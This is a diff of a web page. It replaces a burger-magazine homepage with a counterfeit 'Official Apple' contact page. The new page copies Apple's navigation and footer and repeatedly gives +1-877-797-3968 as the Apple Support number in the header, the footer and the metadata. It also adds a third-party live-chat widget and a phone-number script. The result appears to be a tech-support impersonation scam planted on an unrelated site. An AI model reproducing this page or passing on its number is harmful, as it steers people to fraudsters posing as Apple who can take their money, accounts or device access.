@@ -1,604 +1,379 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5">
-  <title>Ysola Burger Meridian · the burger almanac</title>
-  <meta name="description" content="The definitive guide to burger craft, culture, and culinary geography. Ysola Burger Meridian explores patties, buns, and the stories between.">
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
-    body {
-      background: #faf7f2;
-      font-family: 'Inter', sans-serif;
-      color: #1f1c18;
-      line-height: 1.6;
-      -webkit-font-smoothing: antialiased;
-    }
-    .container {
-      max-width: 1280px;
-      margin: 0 auto;
-      padding: 0 24px;
-    }
-    /* typography */
-    h1, h2, h3, h4, .serif {
-      font-family: 'Instrument Serif', serif;
-      font-weight: 400;
-      letter-spacing: -0.01em;
-    }
-    .display {
-      font-size: clamp(3rem, 8vw, 5.5rem);
-      line-height: 1.05;
-      font-weight: 400;
-    }
-    .heading-xl {
-      font-size: clamp(2.6rem, 5vw, 4rem);
-      line-height: 1.1;
-    }
-    .heading-lg {
-      font-size: clamp(2rem, 3.5vw, 3rem);
-      line-height: 1.2;
-    }
-    .heading-md {
-      font-size: clamp(1.5rem, 2.5vw, 2.2rem);
-      line-height: 1.25;
-    }
-    .heading-sm {
-      font-size: 1.3rem;
-      line-height: 1.3;
-    }
-    .body-lg {
-      font-size: 1.2rem;
-      line-height: 1.7;
-    }
-    .body-sm {
-      font-size: 0.9rem;
-      color: #4d463e;
-    }
-    .text-muted {
-      color: #6b6259;
-    }
-    .uppercase {
-      letter-spacing: 0.04em;
-      text-transform: uppercase;
-      font-weight: 600;
-      font-size: 0.75rem;
-    }
-    /* palette */
-    :root {
-      --primary: #b45f3a;
-      --primary-light: #d9b89a;
-      --secondary: #3d2c1e;
-      --accent: #bb7b4b;
-      --bg: #faf7f2;
-      --surface: #ffffff;
-      --text: #1f1c18;
-      --muted: #6b6259;
-      --border: #e4dbd0;
-      --shadow: 0 12px 30px rgba(0,0,0,0.03), 0 4px 8px rgba(0,0,0,0.02);
-    }
-    a {
-      color: inherit;
-      text-decoration: none;
-    }
-    img {
-      max-width: 100%;
-      height: auto;
-      display: block;
-    }
-    /* navigation — editorial explorer */
-    .nav-header {
-      padding: 24px 0 16px;
-      border-bottom: 1px solid var(--border);
-      background: var(--bg);
-      position: sticky;
-      top: 0;
-      z-index: 10;
-      backdrop-filter: blur(12px);
-      background: rgba(250, 247, 242, 0.88);
-    }
-    .nav-inner {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      flex-wrap: wrap;
-      gap: 12px 24px;
-    }
-    .logo {
-      font-family: 'Instrument Serif', serif;
-      font-size: 2rem;
-      letter-spacing: -0.02em;
-      display: flex;
-      align-items: baseline;
-      gap: 6px;
-    }
-    .logo span {
-      font-size: 1.1rem;
-      font-weight: 400;
-      color: var(--primary);
-      letter-spacing: 0.1em;
-      font-family: 'Inter', sans-serif;
-      text-transform: uppercase;
-    }
-    .nav-links {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 20px 32px;
-      font-weight: 500;
-      font-size: 0.9rem;
-      align-items: center;
-    }
-    .nav-links a {
-      border-bottom: 1px solid transparent;
-      transition: border 0.2s;
-    }
-    .nav-links a:hover {
-      border-bottom-color: var(--primary);
-    }
-    .search-icon {
-      background: var(--surface);
-      border-radius: 40px;
-      padding: 6px 16px 6px 18px;
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      box-shadow: 0 2px 6px rgba(0,0,0,0.02);
-      border: 1px solid var(--border);
-    }
-    .search-icon input {
-      border: none;
-      background: transparent;
-      font-size: 0.9rem;
-      padding: 6px 0;
-      width: 120px;
-      outline: none;
-    }
-    .search-icon input::placeholder {
-      color: #b1a69b;
-    }
-    /* homepage architecture — "The Atlas" */
-    .atlas-grid {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 32px;
-      margin: 40px 0 56px;
-    }
-    @media (max-width: 720px) {
-      .atlas-grid { grid-template-columns: 1fr; gap: 24px; }
-    }
-    .atlas-prime {
-      background: var(--surface);
-      border-radius: 2px;
-      padding: 28px 28px 32px;
-      box-shadow: var(--shadow);
-      border: 1px solid var(--border);
-      display: flex;
-      flex-direction: column;
-    }
-    .atlas-prime .featured-img {
-      margin-bottom: 20px;
-      background: #e4dbd0;
-      border-radius: 2px;
-      overflow: hidden;
-    }
-    .atlas-prime .featured-img img {
-      width: 100%;
-      height: 220px;
-      object-fit: cover;
-      display: block;
-    }
-    .atlas-secondary {
-      display: flex;
-      flex-direction: column;
-      gap: 24px;
-    }
-    .story-card {
-      background: var(--surface);
-      border: 1px solid var(--border);
-      padding: 20px 24px 24px;
-      box-shadow: var(--shadow);
-      transition: 0.15s;
-    }
-    .story-card:hover {
-      border-color: var(--primary-light);
-    }
-    .story-card .meta {
-      display: flex;
-      gap: 16px;
-      font-size: 0.8rem;
-      color: var(--muted);
-      margin: 8px 0 10px;
-      text-transform: uppercase;
-      letter-spacing: 0.03em;
-    }
-    .story-card .excerpt {
-      margin-top: 8px;
-      color: #3d362e;
-    }
-    .chip {
-      background: var(--primary-light);
-      color: #2d1e14;
-      padding: 2px 14px;
-      border-radius: 40px;
-      font-size: 0.7rem;
-      font-weight: 600;
-      letter-spacing: 0.04em;
-      display: inline-block;
-    }
-    /* category explorer */
-    .category-ribbon {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 12px 18px;
-      margin: 24px 0 40px;
-      padding: 18px 0;
-      border-top: 1px solid var(--border);
-      border-bottom: 1px solid var(--border);
-    }
-    .category-ribbon a {
-      font-size: 0.9rem;
-      font-weight: 500;
-      padding: 4px 8px;
-      border-radius: 40px;
-      transition: 0.1s;
-    }
-    .category-ribbon a:hover {
-      background: var(--primary-light);
-      color: #1f1c18;
-    }
-    /* article grid — varied cards */
-    .article-grid {
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      gap: 28px;
-      margin: 40px 0 56px;
-    }
-    @media (max-width: 860px) {
-      .article-grid { grid-template-columns: 1fr 1fr; }
-    }
-    @media (max-width: 520px) {
-      .article-grid { grid-template-columns: 1fr; }
-    }
-    .article-card {
-      background: var(--surface);
-      border: 1px solid var(--border);
-      box-shadow: var(--shadow);
-      transition: 0.15s;
-      display: flex;
-      flex-direction: column;
-    }
-    .article-card .img-wrap {
-      height: 160px;
-      background: #d6cdc0;
-      overflow: hidden;
-    }
-    .article-card .img-wrap img {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-    }
-    .article-card .body {
-      padding: 18px 20px 24px;
-      flex: 1;
-    }
-    .article-card .body .title {
-      font-family: 'Instrument Serif', serif;
-      font-size: 1.4rem;
-      line-height: 1.2;
-      margin: 6px 0 8px;
-    }
-    .article-card .body .meta {
-      font-size: 0.75rem;
-      color: var(--muted);
-      display: flex;
-      gap: 12px;
-      text-transform: uppercase;
-      letter-spacing: 0.04em;
-    }
-    .article-card .body .desc {
-      margin: 10px 0 0;
-      font-size: 0.95rem;
-      color: #3d362e;
-    }
-    .compact-row {
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-      margin: 16px 0 32px;
-    }
-    .row-item {
-      display: flex;
-      gap: 18px;
-      align-items: center;
-      padding: 12px 0;
-      border-bottom: 1px solid #ede6dc;
-    }
-    .row-item:last-child { border-bottom: none; }
-    .row-item .num {
-      font-family: 'Instrument Serif', serif;
-      font-size: 1.8rem;
-      color: var(--primary-light);
-      width: 40px;
-    }
-    /* full article page */
-    .article-full {
-      max-width: 820px;
-      margin: 40px auto;
-      background: var(--surface);
-      padding: 48px 56px;
-      border: 1px solid var(--border);
-      box-shadow: var(--shadow);
-    }
-    @media (max-width: 680px) {
-      .article-full { padding: 28px 20px; }
-    }
-    .article-full .toc {
-      background: #f4efe8;
-      padding: 20px 24px;
-      margin: 24px 0 32px;
-      border-left: 4px solid var(--primary);
-    }
-    .article-full .toc ul {
-      list-style: none;
-      display: flex;
-      flex-wrap: wrap;
-      gap: 8px 24px;
-    }
-    .article-full .toc li a {
-      font-weight: 500;
-      border-bottom: 1px dotted transparent;
-    }
-    .article-full .toc li a:hover { border-bottom-color: var(--primary); }
-    .article-full h2 { margin: 32px 0 12px; }
-    .article-full h3 { margin: 24px 0 8px; }
-    .article-full p { margin: 0 0 20px; }
-    .article-full .infographic {
-      background: #f4efe8;
-      padding: 24px;
-      margin: 32px 0;
-      border-radius: 2px;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-    }
-    .article-full .infographic svg {
-      max-width: 100%;
-      height: auto;
-    }
-    .article-full .faq {
-      background: #faf7f2;
-      padding: 20px 24px;
-      margin: 32px 0;
-      border: 1px solid var(--border);
-    }
-    .article-full .faq dt {
-      font-weight: 600;
-      margin: 16px 0 4px;
-    }
-    /* footer */
-    .footer {
-      margin-top: 64px;
-      border-top: 1px solid var(--border);
-      padding: 48px 0 32px;
-      background: #f4efe8;
-    }
-    .footer-grid {
-      display: grid;
-      grid-template-columns: 2fr 1fr 1fr 1fr;
-      gap: 40px;
-    }
-    @media (max-width: 720px) {
-      .footer-grid { grid-template-columns: 1fr 1fr; }
-    }
-    @media (max-width: 460px) {
-      .footer-grid { grid-template-columns: 1fr; }
-    }
-    .footer-grid h4 {
-      font-family: 'Instrument Serif', serif;
-      font-size: 1.2rem;
-      margin-bottom: 12px;
-    }
-    .footer-grid ul {
-      list-style: none;
-    }
-    .footer-grid li {
-      margin: 8px 0;
-      font-size: 0.9rem;
-    }
-    .footer-bottom {
-      margin-top: 40px;
-      border-top: 1px solid #d6cdc0;
-      padding-top: 24px;
-      font-size: 0.8rem;
-      color: var(--muted);
-      display: flex;
-      flex-wrap: wrap;
-      justify-content: space-between;
-    }
-    .footer-bottom a { margin-left: 24px; }
-    /* buttons */
-    .btn-outline {
-      border: 1px solid var(--primary);
-      background: transparent;
-      padding: 8px 24px;
-      border-radius: 40px;
-      font-weight: 500;
-      transition: 0.1s;
-      display: inline-block;
-    }
-    .btn-outline:hover {
-      background: var(--primary);
-      color: white;
-    }
-    /* responsive micro */
-    @media (max-width: 560px) {
-      .nav-inner { flex-direction: column; align-items: stretch; }
-      .search-icon input { width: 100%; }
-    }
-  </style>
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+
+<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-TI-_ABfYHKQY1aReo2_Yy.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+
+
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
+
 </head>
+
 <body>
-  <!-- navigation -->
-  <header class="nav-header">
-    <div class="container nav-inner">
-      <div class="logo">Ysola <span>Burger Meridian</span></div>
-      <div class="nav-links">
-      <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li> 
-                    <li><a href="disclaimer.html">Disclaimer</a></li>
-                    <li><a href="categories.html">Categories</a></li>
-        <div class="search-icon">
-          <span style="opacity:0.6;">🔍</span>
-          <input type="text" placeholder="search burgers...">
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
         </div>
-      </div>
-    </div>
-  </header>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-  <main class="container">
-    <!-- homepage: atlas grid -->
-    <div class="atlas-grid">
-      <div class="atlas-prime">
-        <div class="featured-img">
-          <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='400' height='220' viewBox='0 0 400 220'%3E%3Crect width='400' height='220' fill='%23b45f3a'/%3E%3Ccircle cx='140' cy='100' r='44' fill='%23d9b89a'/%3E%3Ccircle cx='240' cy='120' r='32' fill='%23bb7b4b'/%3E%3Ccircle cx='320' cy='80' r='28' fill='%23e4dbd0'/%3E%3C/svg%3E" alt="Burger composition: patty, bun, and flavor layers">
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-877-797-3968 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
+
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </div>
+
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-877-797-3968
+			 " property="telephone">
+            </section>
         </div>
-        <span class="chip">featured</span>
-        <h2 class="heading-lg" style="margin: 8px 0 4px;">The Meridian Burger: where latitude meets flavor</h2>
-        <div class="meta" style="display:flex; gap:16px; font-size:0.8rem; color:var(--muted);">
-          <span>By Eliza G. · 12 min read</span>
-          <span>📅 Aug 19, 2026</span>
-        </div>
-        <p class="body-sm" style="margin-top:12px;">At the crossing of technique and terroir, the Ysola burger emerges as a new archetype — juicy, layered, and deeply rooted in culinary geography. We trace its journey from coastal smoke to urban griddle.</p>
-        <a href="#" style="margin-top:16px; align-self:flex-start;" class="btn-outline">read full atlas</a>
-      </div>
-      <div class="atlas-secondary">
-        <div class="story-card">
-          <span class="chip">guide</span>
-          <h3 class="heading-sm">The perfect smash: technique & timing</h3>
-          <div class="meta"><span>Aug 18, 2026</span> <span>•</span> <span>6 min</span></div>
-          <p class="excerpt">How the thin, lacy patty became a modern classic. We break down heat, pressure, and the Maillard reaction.</p>
-        </div>
-        <div class="story-card">
-          <span class="chip">regional</span>
-          <h3 class="heading-sm">Buns of the world: potato, brioche, and beyond</h3>
-          <div class="meta"><span>Aug 15, 2026</span> <span>•</span> <span>8 min</span></div>
-          <p class="excerpt">From Portuguese bolo to Japanese shokupan, the bun defines the bite. A global survey.</p>
-        </div>
-      </div>
-    </div>
+    </footer>
 
-    <!-- category ribbon -->
-    <div class="category-ribbon">
-      <a href="#"><strong>all</strong></a>
-      <a href="#">Classic</a>
-      <a href="#">Smash</a>
-      <a href="#">Regional</a>
-      <a href="#">Technique</a>
-      <a href="#">Sauce</a>
-      <a href="#">Cheese</a>
-      <a href="#">Bun</a>
-      <a href="#">Vegetarian</a>
-    </div>
 
-    <!-- article grid: varied cards -->
-    <div class="article-grid">
-      <article class="article-card">
-        <div class="img-wrap"><img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='300' height='160' viewBox='0 0 300 160'%3E%3Crect width='300' height='160' fill='%233d2c1e'/%3E%3Ccircle cx='80' cy='70' r='34' fill='%23b45f3a'/%3E%3Ccircle cx='200' cy='90' r='24' fill='%23d9b89a'/%3E%3C/svg%3E" alt="Cast iron skillet with burger patty"></div>
-        <div class="body"><span class="chip">technique</span><h3 class="title">Cast iron vs. flat top: the heat debate</h3><div class="meta">Aug 17, 2026 · 5 min</div><p class="desc">We compare heat retention, crust formation, and the role of the spatula.</p></div>
-      </article>
-      <article class="article-card">
-        <div class="img-wrap"><img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='300' height='160' viewBox='0 0 300 160'%3E%3Crect width='300' height='160' fill='%23bb7b4b'/%3E%3Ccircle cx='120' cy='70' r='28' fill='%23e4dbd0'/%3E%3Ccircle cx='200' cy='100' r='22' fill='%23b45f3a'/%3E%3C/svg%3E" alt="Burger with cheese and sauce"></div>
-        <div class="body"><span class="chip">sauce</span><h3 class="title">The secret sauce: umami, acid, and cream</h3><div class="meta">Aug 14, 2026 · 7 min</div><p class="desc">Why sauce is the soul of the burger. We deconstruct 5 iconic sauces.</p></div>
-      </article>
-      <article class="article-card">
-        <div class="img-wrap"><img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='300' height='160' viewBox='0 0 300 160'%3E%3Crect width='300' height='160' fill='%236b6259'/%3E%3Ccircle cx='150' cy='70' r='38' fill='%23d9b89a'/%3E%3C/svg%3E" alt="Vegetable burger"></div>
-        <div class="body"><span class="chip">vegetarian</span><h3 class="title">Beyond meat: plant-based patties that perform</h3><div class="meta">Aug 12, 2026 · 6 min</div><p class="desc">From lentils to mushrooms, we taste and test the best alt-burgers.</p></div>
-      </article>
-    </div>
 
-    <!-- compact row: numbered list style -->
-    <div class="compact-row">
-      <div class="row-item"><span class="num">01</span><div><strong>Burger economics:</strong> why the $5 burger is a miracle of logistics <span style="color:var(--muted); font-size:0.8rem;">· 4 min read</span></div></div>
-      <div class="row-item"><span class="num">02</span><div><strong>Cheese science:</strong> American, cheddar, or blue — melting points and flavor <span style="color:var(--muted); font-size:0.8rem;">· 5 min read</span></div></div>
-      <div class="row-item"><span class="num">03</span><div><strong>Smash vs. thick:</strong> a side-by-side taste test at 5 burger joints <span style="color:var(--muted); font-size:0.8rem;">· 8 min read</span></div></div>
-    </div>
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
 
-    <!-- full article example (long-form) -->
-    <article class="article-full" id="article-example">
-      <h1 class="heading-xl">The Meridian Burger: a culinary geography</h1>
-      <div style="display:flex; gap:20px; font-size:0.9rem; color:var(--muted); border-bottom:1px solid var(--border); padding-bottom:16px;">
-        <span>By Clara Ysola</span> <span>Aug 19, 2026</span> <span>· 12 min read</span>
-      </div>
-      <div class="toc"><strong>Contents</strong><ul><li><a href="#">1. Origins</a></li><li><a href="#">2. The patty</a></li><li><a href="#">3. Bun architecture</a></li><li><a href="#">4. Sauce as signature</a></li></ul></div>
-      <p style="font-size:1.15rem; line-height:1.8;">The Ysola Burger Meridian is not a single recipe — it is a philosophy. It begins with the idea that a burger can express a place, a climate, a culture. In this long-form atlas, we explore the five pillars of the Meridian burger: patty, bun, sauce, cheese, and assembly. Each pillar carries the weight of history and the promise of innovation.</p>
-      <h2>1. Origins of the Meridian</h2>
-      <p>The concept was born in coastal towns where smoke from oak and hickory mingles with sea salt. The “meridian” refers to the line of flavor that runs from the grill to the palate. It is not a style but a standard — a benchmark for burger excellence.</p>
-      <h2>2. The Patty: grind, fat, and crust</h2>
-      <p>We advocate for a coarse grind of chuck and brisket, with a fat ratio of 20–25%. The patty is pressed thin for maximum surface area, allowing the Maillard reaction to produce a deep, nutty crust. The center remains tender and juicy.</p>
-      <div class="infographic">
-        <svg width="400" height="120" viewBox="0 0 400 120" style="max-width:100%;"><rect width="400" height="120" fill="#f4efe8" rx="4"/><text x="20" y="30" font-family="Inter" font-size="14" fill="#1f1c18">Maillard reaction intensity</text><rect x="20" y="45" width="80" height="16" fill="#b45f3a" rx="3"/><rect x="110" y="45" width="160" height="16" fill="#bb7b4b" rx="3"/><rect x="280" y="45" width="100" height="16" fill="#d9b89a" rx="3"/><text x="20" y="90" font-family="Inter" font-size="12" fill="#3d2c1e">▸ Optimal crust: 190–200°C</text><text x="20" y="108" font-family="Inter" font-size="12" fill="#3d2c1e">▸ Carryover cooking: +5°C final</text></svg>
-        <p style="margin-top:12px; font-size:0.85rem; color:var(--muted);">Infographic: heat and crust development</p>
-      </div>
-      <h2>3. Bun Architecture</h2>
